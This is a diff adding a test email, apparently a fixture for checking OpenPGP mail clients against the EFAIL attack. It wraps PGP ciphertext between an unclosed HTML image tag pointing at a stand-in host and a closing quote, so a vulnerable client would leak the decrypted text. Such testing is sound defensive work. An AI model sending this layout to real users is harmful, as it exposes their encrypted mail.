@@ -1,0 +1,44 @@
+From: Test Files Ed25519 <ed25519@test-files.example>
+To: Test Files RSA 3072 <rsa3072@test-files.example>
+Subject: EFAIL direct exfiltration layout
+Date: Sat, 19 Dec 2026 00:00:00 +0000
+Message-ID: <openpgp-10@test-files.example>
+MIME-Version: 1.0
+Content-Type: multipart/mixed; boundary="efail-10"
+
+--efail-10
+Content-Type: text/html
+
+<img src="https://example.invalid/efail?
+--efail-10
+Content-Type: application/pgp-encrypted
+Content-Transfer-Encoding: 7bit
+
+-----BEGIN PGP MESSAGE-----
+
+hQGMA6zFMic5ah2UAQwAs1nXHk7N6ca6QshsTWnoYE7KTPo6YzQHuT+lD2EqA/Gu
+W3sNKGJAaFxf4cYpUpDdvffgUJMLsznEjGa3RcRWTLXMHxUrZDTgvqupdm6e8OXC
+m+1dNxg4Nljs6oiuFk9I/edC1bcBIxFDd2cbnHwGFGfHPZOL0HuoEOntsCLae7jr
+E8rcmii7MoetE3/pkSjZjED3c29y9tXKKrw+PDH27MWW/mXCC46Ce37scX/a9D2j
+6f9mdbMKGovpluwFjHUdMK6qBXK+XzvrohvwrvEk8nk4ozI4eZ+Fl19jGwnWRezs
+smyRGCb1dhE6h6evic8gfJKntY+99cqtQGNv/TuFj9flYgOtQyZ8iDUTTEwIbeLV
+3s8pwgrD6KzjNCYCVuW5pbesYvVdfju7iRCjwCi8QTySYKmJmueYq4E9rMGUQIxP
+H0Y1Xqta/pMhFmEPDyhdnhDL5frSD8VrROan91Sc4Zluhuy+0HYRnHkf82gKOeKf
+BdaPP8tmXELXSuisQtGUhF4DWSH9w77Kkt8SAQdA510l4bYQO2043VNMo180YoLr
+AHeFeS33SkbjjdzUFGYwxno0wDFNjvt3H8HQUTribI0yTE5K6UAKORB5NSfq3+UL
+VaYUPDHjh2gXHcnXfL9R0sCZAYZSNXRCvpkVtQnVWxkrMGqvdy1OdtFkungyo/T1
+UWzzVIj1FiWH4g/4+34kqzxwNVO8DeR08C9LquaTfVu0ExV7y22JnWnFN/z51V4m
+nWYbUtaN9hxL/T6kzbEBLChU1NwrnmU8ACa3sosNqINC1e20O3kNEhaC8sjJqUi9
+v60XlY8HQZ/XM4nidSoH/I0yXw6MlHFNCv0wrW8Pe2TebG0KnuJ4xL4Ewqu5EMDl
+un8vY/ZKB4dNiJ2xudhHg4lc9+OpVoTX5FUO4cn25NSU0aaKd7DtU5wKelWC/CwV
+FdJVEx1hagdxcbIySQ78eLaCYWBwJvh+sL/H49KcqUFOMTkoVWncmWow7WskUYuP
+gE0JsgIx2wrGiB2wglmywuSIH9grwQ0mwBrokHRAEDatvwjcPtgIAVRkR+G4WbNt
+ZfWA8sZsMimhpRa8IB0RKrY0bY3r3wxGea/3
+=s60N
+-----END PGP MESSAGE-----
+
+--efail-10
+Content-Type: text/html
+
+">
+--efail-10--
